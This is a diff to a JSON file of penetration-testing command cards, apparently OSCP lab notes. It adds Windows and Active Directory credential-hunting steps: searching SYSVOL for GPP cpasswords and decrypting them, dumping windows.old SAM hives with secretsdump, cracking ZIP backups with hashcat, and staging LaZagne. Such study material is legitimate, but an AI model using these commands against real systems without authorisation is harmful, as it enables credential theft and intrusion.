@@ -17216,6 +17216,28 @@
     "env": "kali"
    },
    {
+    "cmd": "cmd /c \"findstr /S /I cpassword \\\\<DOMAIN>\\sysvol\\<DOMAIN>\\policies\\*.xml\"",
+    "explanation": "On-box cmd: search readable SYSVOL policy XML for a GPP cpassword. Keep the share-wide spider_plus check above.",
+    "section": "ON THE BOX"
+   },
+   {
+    "cmd": "gpp-decrypt '<CPASSWORD>'",
+    "explanation": "Kali: decode a cpassword found in policy XML. Record the resulting credential in Loot.",
+    "section": "FROM KALI · domain user",
+    "env": "kali"
+   },
+   {
+    "cmd": "cmd /c \"dir /s /b C:\\web.config C:\\*.zip C:\\*.bak 2>nul\"",
+    "explanation": "On-box cmd: inspect backed-up web.config files for connectionStrings and domain service credentials. Extract a protected backup on Kali first.",
+    "section": "ON THE BOX"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "AD follow-up: a member host’s windows.old hives may contain a useful old local-admin account. Verify its scope and access before trying it on the DC. Continue with the existing AD path cards for any domain rights.",
+    "section": "FROM KALI · domain user"
+   },
+   {
     "cmd": "dctime $DC_IP bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
     "explanation": "Collect as this user, Mark as Owned, Shortest Path from Owned Principals. The path to DA often starts at a plain user",
     "section": "FROM KALI · domain user",
@@ -17301,7 +17323,7 @@
   "id": "v3-sa-41",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Password hunting on Windows",
-  "description": "Windows stores credentials everywhere: registry autologon, saved creds, config files, SAM backups, unattended install files.",
+  "description": "Windows stores credentials everywhere: registry autologon, saved creds, config files, SAM backups, unattended install files. LaZagne is an optional stored-credential check once LaZagne.exe is staged in ~/evil.",
   "commands": [
    {
     "cmd": "cmdkey /list",
@@ -17323,7 +17345,8 @@
    {
     "cmd": "cmd /c \"dir /s /b C:\\Users\\*ConsoleHost_history.txt 2>nul\"",
     "explanation": "PowerShell history for every user - lives under AppData\\Roaming\\...\\PSReadLine\\ConsoleHost_history.txt. `type` each one that turns up. The old `findstr /v AppData` sweep hid these - one of the most common password finds on OSCP labs.",
-    "section": "PS HISTORY"
+    "section": "PS HISTORY",
+    "callout": "PowerShell: -EncodedCommand is UTF-16LE Base64. Display a copied value with [System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String('PASTE_BASE64_HERE')). Inspect each layer as text. Never execute an unknown chain."
    }
   ],
   "links": [
@@ -17388,6 +17411,22 @@
   ],
   "alternatives": [
    {
+    "cmd": "cmd /c \"dir /s /b C:\\windows.old\\*SAM* C:\\windows.old\\*SYSTEM* C:\\windows.old\\*SECURITY* 2>nul\"",
+    "explanation": "On-box cmd: a Windows upgrade can leave old hives under System32\\config or System32. Copy SAM, SYSTEM and SECURITY to Kali, then parse a second set of local NTLM hashes with impacket-secretsdump -sam sam -system sys -security sec LOCAL. On a domain-joined member, carry any promising result to the AD low-priv loot card.",
+    "section": "WINDOWS.OLD"
+   },
+   {
+    "cmd": "cmd /c \"dir /s /b C:\\*.zip C:\\*.7z C:\\*.bak 2>nul\"",
+    "explanation": "On-box cmd: locate backup archives. Copy a relevant backup to Kali before opening or cracking it.",
+    "section": "BACKUPS"
+   },
+   {
+    "cmd": "zip2john backup.zip > backup.hash && hashcat --identify backup.hash",
+    "explanation": "Kali: extract the ZIP hash and identify its format. Choose the matching hashcat mode, then try backup.hash with plain /usr/share/wordlists/rockyou.txt.",
+    "section": "BACKUPS",
+    "env": "kali"
+   },
+   {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
     "client": "ligolo",
     "workflow": true,
@@ -17420,11 +17459,6 @@
     "explanation": "Script Block Logging keeps the whole command, decoded, even when the history file was cleared - event 4104 is the one to read",
     "section": "PS HISTORY",
     "fallback": true
-   },
-   {
-    "cmd": "cmd /c \"if exist C:\\windows.old\\Windows\\System32\\config\\SAM (echo OK) else (echo MISSING)\"",
-    "explanation": "Old SAM backup left behind by a Windows upgrade. If it is there, copy it with the SYSTEM hive and secretsdump it on Kali for a second set of local NTLMs.",
-    "section": "WINDOWS.OLD"
    },
    {
     "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultPassword",
@@ -17596,6 +17630,11 @@
     "id": "v3-pivot-0",
     "title": "Ligolo-ng — the pivot to reach for first",
     "why": "set up the return path for an internal callback"
+   },
+   {
+    "id": "v4-ad-lowpriv",
+    "title": "AD low-priv loot",
+    "why": "follow up an old member-host hive on the AD set"
    }
   ],
   "shells": [
